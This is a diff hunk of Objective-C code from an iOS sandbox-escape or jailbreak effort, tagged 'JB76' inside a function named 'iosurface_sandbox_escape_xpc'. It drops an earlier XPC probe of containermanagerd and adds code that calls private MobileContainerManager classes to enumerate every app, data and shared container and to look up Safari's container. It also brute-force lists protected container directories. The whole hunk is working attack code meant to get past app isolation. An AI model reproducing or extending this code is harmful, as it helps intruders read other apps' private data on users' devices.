@@ -49951,110 +49951,176 @@ void iosurface_sandbox_escape_xpc(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnul
                     log(@"JB76: EE0b NSFileProviderManager class not found");
                 }
 
-                log(@"JB76: --- EE0c: Deep probe containermanagerd ---");
-                if (xpc_c_create && xpc_c_resume && xpc_dict_new && xpc_send_wr && xpc_set_h) {
-                    void *cmConn = xpc_c_create("com.apple.containermanagerd", NULL, 0);
-                    if (cmConn) {
-                        __block BOOL cm_dead = NO;
-                        xpc_set_h(cmConn, ^(void *ev) {
-                            void *evType = xpc_typ ? xpc_typ(ev) : NULL;
-                            if (evType == xpc_type_error) cm_dead = YES;
-                        });
-                        xpc_c_resume(cmConn);
-                        usleep(200000);
+                log(@"JB76: --- EE0c: MCM deep selector + direct path probe ---");
 
-                        if (cm_dead) {
-                            log(@"JB76: EE0c containermanagerd DEAD before probe");
-                        } else {
-                            typedef void (*xpc_dict_set_uint64_fn)(void *, const char *, uint64_t);
-                            xpc_dict_set_uint64_fn xpc_dict_u64 = (xpc_dict_set_uint64_fn)dlsym(RTLD_DEFAULT, "xpc_dictionary_set_uint64");
-                            typedef void *(*xpc_string_create_fn)(const char *);
-                            xpc_string_create_fn xpc_str_new = (xpc_string_create_fn)dlsym(RTLD_DEFAULT, "xpc_string_create");
-                            typedef void *(*xpc_array_create_fn)(const void **, size_t);
-                            xpc_array_create_fn xpc_arr_new = (xpc_array_create_fn)dlsym(RTLD_DEFAULT, "xpc_array_create");
-                            typedef void (*xpc_dict_set_value_fn)(void *, const char *, void *);
-                            xpc_dict_set_value_fn xpc_dict_val = (xpc_dict_set_value_fn)dlsym(RTLD_DEFAULT, "xpc_dictionary_set_value");
+                void *hMCM = dlopen("/System/Library/PrivateFrameworks/MobileContainerManager.framework/MobileContainerManager", RTLD_NOW);
+                log([NSString stringWithFormat:@"JB76: EE0c dlopen MCM=%p", hMCM]);
 
-                            const char *cmds[] = {
-                                "LookupContainerIdentifier",
-                                "GetContainerPath",
-                                "AllContainerIdentifiers",
-                                "ContainerClassForIdentifier",
-                                "GetSystemContainerPath",
-                                "MCMQueryContainers"
-                            };
-                            const char *classes[] = {
-                                "kMCMContainerClassApplication",
-                                "kMCMContainerClassGroup",
-                                "kMCMContainerClassPluginKitPlugin",
-                                "kMCMContainerClassSystemContainer"
-                            };
-                            int cmd_count = sizeof(cmds) / sizeof(cmds[0]);
+                typedef id (*msgSendFn)(id, SEL, ...);
+                msgSendFn mcmMsgSend = (msgSendFn)dlsym(RTLD_DEFAULT, "objc_msgSend");
 
-                            for (int ci = 0; ci < cmd_count && !cm_dead; ci++) {
-                                void *msg = xpc_dict_new(NULL, NULL, 0);
-                                if (!msg) continue;
+                Class mcmContainerClass = NSClassFromString(@"MCMContainer");
+                Class mcmAppClass = NSClassFromString(@"MCMAppContainer");
+                Class mcmDataClass = NSClassFromString(@"MCMAppDataContainer");
+                Class mcmSharedClass = NSClassFromString(@"MCMSharedDataContainer");
+                Class mcmPluginClass = NSClassFromString(@"MCMPluginKitPluginDataContainer");
+                Class mcmSysClass = NSClassFromString(@"MCMSystemDataContainer");
+                log([NSString stringWithFormat:@"JB76: EE0c Base=%p App=%p Data=%p Shared=%p Plugin=%p Sys=%p",
+                      mcmContainerClass, mcmAppClass, mcmDataClass, mcmSharedClass, mcmPluginClass, mcmSysClass]);
 
-                                if (xpc_dict_str) xpc_dict_str(msg, "command", cmds[ci]);
-                                if (xpc_dict_u64) xpc_dict_u64(msg, "command-int", (uint64_t)ci);
-                                if (ci < 4 && xpc_dict_str) xpc_dict_str(msg, "container-class", classes[ci % 4]);
-                                if (xpc_dict_str) xpc_dict_str(msg, "identifier", "com.apple.mobilesafari");
-                                if (xpc_dict_u64) xpc_dict_u64(msg, "persona-unique-string", 0);
-                                if (xpc_dict_u64) xpc_dict_u64(msg, "user-id", 501);
-                                if (xpc_dict_i64) xpc_dict_i64(msg, "op", (int64_t)ci);
+                NSString *myBundleId = [[NSBundle mainBundle] bundleIdentifier];
 
-                                __block NSString *cmReply = nil;
-                                dispatch_semaphore_t cmSem = dispatch_semaphore_create(0);
-                                xpc_send_wr(cmConn, msg, NULL, ^(void *reply) {
-                                    if (xpc_desc) {
-                                        const char *d = xpc_desc(reply);
-                                        if (d) {
-                                            cmReply = [NSString stringWithUTF8String:d];
-                                            free((void *)d);
-                                        }
-                                    }
-                                    dispatch_semaphore_signal(cmSem);
-                                });
-                                BOOL cmT = dispatch_semaphore_wait(cmSem, dispatch_time(DISPATCH_TIME_NOW, 4 * NSEC_PER_SEC)) != 0;
-                                NSString *trunc = cmReply;
-                                if (trunc.length > 400) trunc = [trunc substringToIndex:400];
-                                log([NSString stringWithFormat:@"JB76: EE0c cmd[%d]=%s timeout=%d dead=%d", ci, cmds[ci], cmT, cm_dead]);
-                                if (trunc) {
-                                    log([NSString stringWithFormat:@"JB76: EE0c reply[%d]: %@", ci, trunc]);
-                                }
-                                usleep(100000);
-                            }
+                NSArray *classNames = @[@"MCMContainer", @"MCMAppContainer", @"MCMAppDataContainer",
+                                        @"MCMSharedDataContainer", @"MCMPluginKitPluginDataContainer",
+                                        @"MCMSystemDataContainer"];
+                NSArray *selNames = @[@"containerWithIdentifier:error:",
+                                      @"containerWithIdentifier:createIfNecessary:existed:error:",
+                                      @"allContainersWithError:",
+                                      @"enumerateContainersWithBlock:",
+                                      @"containerWithIdentifier:persona:error:",
+                                      @"_containerWithIdentifier:error:",
+                                      @"existingContainerWithIdentifier:error:",
+                                      @"tempContainerWithError:"];
 
-                            if (!cm_dead) {
-                                log(@"JB76: EE0c trying path lookup for our own bundle...");
-                                NSString *myBundle = [[NSBundle mainBundle] bundleIdentifier];
-                                void *msg2 = xpc_dict_new(NULL, NULL, 0);
-                                if (msg2 && myBundle) {
-                                    if (xpc_dict_str) xpc_dict_str(msg2, "command", "LookupContainerIdentifier");
-                                    if (xpc_dict_str) xpc_dict_str(msg2, "identifier", myBundle.UTF8String);
-                                    if (xpc_dict_str) xpc_dict_str(msg2, "container-class", "kMCMContainerClassApplication");
-                                    if (xpc_dict_u64) xpc_dict_u64(msg2, "user-id", 501);
-
-                                    __block NSString *myReply = nil;
-                                    dispatch_semaphore_t mySem = dispatch_semaphore_create(0);
-                                    xpc_send_wr(cmConn, msg2, NULL, ^(void *reply) {
-                                        if (xpc_desc) {
-                                            const char *d = xpc_desc(reply);
-                                            if (d) {
-                                                myReply = [NSString stringWithUTF8String:d];
-                                                free((void *)d);
-                                            }
-                                        }
-                                        dispatch_semaphore_signal(mySem);
-                                    });
-                                    dispatch_semaphore_wait(mySem, dispatch_time(DISPATCH_TIME_NOW, 4 * NSEC_PER_SEC));
-                                    NSString *trunc2 = myReply;
-                                    if (trunc2.length > 500) trunc2 = [trunc2 substringToIndex:500];
-                                    log([NSString stringWithFormat:@"JB76: EE0c own bundle=%@ reply: %@", myBundle, trunc2 ?: @"timeout"]);
-                                }
-                            }
+                for (NSString *cn in classNames) {
+                    Class cls = NSClassFromString(cn);
+                    if (!cls) continue;
+                    log([NSString stringWithFormat:@"JB76: EE0c --- %@ selectors ---", cn]);
+                    for (NSString *sn in selNames) {
+                        SEL sel = NSSelectorFromString(sn);
+                        BOOL hasIt = [cls respondsToSelector:sel];
+                        if (hasIt) {
+                            log([NSString stringWithFormat:@"JB76: EE0c %@ +%@ = YES", cn, sn]);
                         }
-                        xpc_c_cancel(cmConn);
+                    }
+                }
+
+                if (mcmAppClass && mcmMsgSend) {
+                    SEL allSel = NSSelectorFromString(@"allContainersWithError:");
+                    if ([mcmAppClass respondsToSelector:allSel]) {
+                        log(@"JB76: EE0c trying allContainersWithError: on MCMAppContainer");
+                        NSError *allErr = nil;
+                        typedef NSArray *(*allFn)(id, SEL, NSError **);
+                        allFn allCall = (allFn)mcmMsgSend;
+                        NSArray *allC = allCall(mcmAppClass, allSel, &allErr);
+                        log([NSString stringWithFormat:@"JB76: EE0c ALL count=%lu err=%@", (unsigned long)allC.count, allErr]);
+                        for (NSUInteger ai = 0; ai < allC.count && ai < 20; ai++) {
+                            id c = allC[ai];
+                            log([NSString stringWithFormat:@"JB76: EE0c ALL[%lu]=%@", (unsigned long)ai, c]);
+                        }
+                    }
+
+                    SEL createSel = NSSelectorFromString(@"containerWithIdentifier:createIfNecessary:existed:error:");
+                    if ([mcmAppClass respondsToSelector:createSel]) {
+                        log(@"JB76: EE0c trying createIfNecessary variant");
+                        typedef id (*createFn)(id, SEL, NSString *, BOOL, BOOL *, NSError **);
+                        createFn createCall = (createFn)mcmMsgSend;
+                        BOOL existed = NO;
+                        NSError *crErr = nil;
+                        id crC = createCall(mcmAppClass, createSel, @"com.apple.mobilesafari", NO, &existed, &crErr);
+                        log([NSString stringWithFormat:@"JB76: EE0c createIfNec safari=%@ existed=%d err=%@", crC, existed, crErr]);
+                    }
+
+                    SEL personaSel = NSSelectorFromString(@"containerWithIdentifier:persona:error:");
+                    if ([mcmAppClass respondsToSelector:personaSel]) {
+                        log(@"JB76: EE0c trying persona variant");
+                        typedef id (*personaFn)(id, SEL, NSString *, id, NSError **);
+                        personaFn personaCall = (personaFn)mcmMsgSend;
+                        NSError *pErr = nil;
+                        id pC = personaCall(mcmAppClass, personaSel, @"com.apple.mobilesafari", nil, &pErr);
+                        log([NSString stringWithFormat:@"JB76: EE0c persona safari=%@ err=%@", pC, pErr]);
+                    }
+                }
+
+                if (mcmDataClass && mcmMsgSend) {
+                    SEL allSel = NSSelectorFromString(@"allContainersWithError:");
+                    if ([mcmDataClass respondsToSelector:allSel]) {
+                        log(@"JB76: EE0c trying allContainersWithError: on MCMAppDataContainer");
+                        NSError *allErr = nil;
+                        typedef NSArray *(*allFn)(id, SEL, NSError **);
+                        allFn allCall = (allFn)mcmMsgSend;
+                        NSArray *allD = allCall(mcmDataClass, allSel, &allErr);
+                        log([NSString stringWithFormat:@"JB76: EE0c DATA ALL count=%lu err=%@", (unsigned long)allD.count, allErr]);
+                        for (NSUInteger di = 0; di < allD.count && di < 20; di++) {
+                            log([NSString stringWithFormat:@"JB76: EE0c DATA[%lu]=%@", (unsigned long)di, allD[di]]);
+                        }
+                    }
+                }
+
+                if (mcmSharedClass && mcmMsgSend) {
+                    SEL allSel = NSSelectorFromString(@"allContainersWithError:");
+                    if ([mcmSharedClass respondsToSelector:allSel]) {
+                        log(@"JB76: EE0c trying allContainersWithError: on MCMSharedDataContainer");
+                        NSError *allErr = nil;
+                        typedef NSArray *(*allFn)(id, SEL, NSError **);
+                        allFn allCall = (allFn)mcmMsgSend;
+                        NSArray *allS = allCall(mcmSharedClass, allSel, &allErr);
+                        log([NSString stringWithFormat:@"JB76: EE0c SHARED ALL count=%lu err=%@", (unsigned long)allS.count, allErr]);
+                        for (NSUInteger si = 0; si < allS.count && si < 20; si++) {
+                            log([NSString stringWithFormat:@"JB76: EE0c SHARED[%lu]=%@", (unsigned long)si, allS[si]]);
+                        }
+                    }
+                }
+
+                log(@"JB76: EE0c --- OWN container deep inspect ---");
+                if (mcmAppClass && mcmMsgSend) {
+                    typedef id (*cFn)(id, SEL, NSString *, NSError **);
+                    cFn cCall = (cFn)mcmMsgSend;
+                    NSError *ownErr = nil;
+                    SEL cSel = NSSelectorFromString(@"containerWithIdentifier:error:");
+                    id ownC = cCall(mcmAppClass, cSel, myBundleId, &ownErr);
+                    if (ownC) {
+                        SEL urlSel = NSSelectorFromString(@"url");
+                        if ([ownC respondsToSelector:urlSel]) {
+                            NSURL *u = [ownC performSelector:urlSel];
+                            log([NSString stringWithFormat:@"JB76: EE0c OWN BUNDLE=%@", u]);
+                        }
+                        SEL idSel = NSSelectorFromString(@"identifier");
+                        if ([ownC respondsToSelector:idSel]) {
+                            log([NSString stringWithFormat:@"JB76: EE0c OWN ID=%@", [ownC performSelector:idSel]]);
+                        }
+                        SEL uuidSel = NSSelectorFromString(@"uniqueIdentifier");
+                        if ([ownC respondsToSelector:uuidSel]) {
+                            log([NSString stringWithFormat:@"JB76: EE0c OWN UUID=%@", [ownC performSelector:uuidSel]]);
+                        }
+                        SEL infoSel = NSSelectorFromString(@"info");
+                        if ([ownC respondsToSelector:infoSel]) {
+                            log([NSString stringWithFormat:@"JB76: EE0c OWN INFO=%@", [ownC performSelector:infoSel]]);
+                        }
+                    }
+                }
+
+                log(@"JB76: EE0c --- Direct path brute-force ---");
+                NSFileManager *fm = [NSFileManager defaultManager];
+                NSArray *probePaths = @[
+                    @"/private/var/containers/Data/Application",
+                    @"/private/var/containers/Shared/SystemGroup",
+                    @"/private/var/containers/Data/System",
+                    @"/private/var/containers/Bundle/Application",
+                    @"/private/var/mobile/Containers/Data/Application",
+                    @"/private/var/mobile/Containers/Shared/AppGroup",
+                    @"/var/containers/Data/Application",
+                    @"/var/mobile/Containers/Data/Application",
+                    @"/private/var/mobile/Library/Caches"
+                ];
+                for (NSString *pp in probePaths) {
+                    BOOL isDir = NO;
+                    BOOL exists = [fm fileExistsAtPath:pp isDirectory:&isDir];
+                    NSError *lsErr = nil;
+                    NSArray *items = nil;
+                    if (exists && isDir) {
+                        items = [fm contentsOfDirectoryAtPath:pp error:&lsErr];
+                    }
+                    log([NSString stringWithFormat:@"JB76: EE0c path %@ ex=%d dir=%d items=%lu err=%@",
+                          pp, exists, isDir, (unsigned long)items.count, lsErr]);
+                    if (items.count > 0) {
+                        NSUInteger show = items.count > 8 ? 8 : items.count;
+                        for (NSUInteger pi = 0; pi < show; pi++) {
+                            log([NSString stringWithFormat:@"JB76: EE0c  [%lu]=%@", (unsigned long)pi, items[pi]]);
+                        }
+                        if (items.count > 8) {
+                            log([NSString stringWithFormat:@"JB76: EE0c  ...+%lu more", (unsigned long)(items.count - 8)]);
+                        }
                     }
                 }
             }
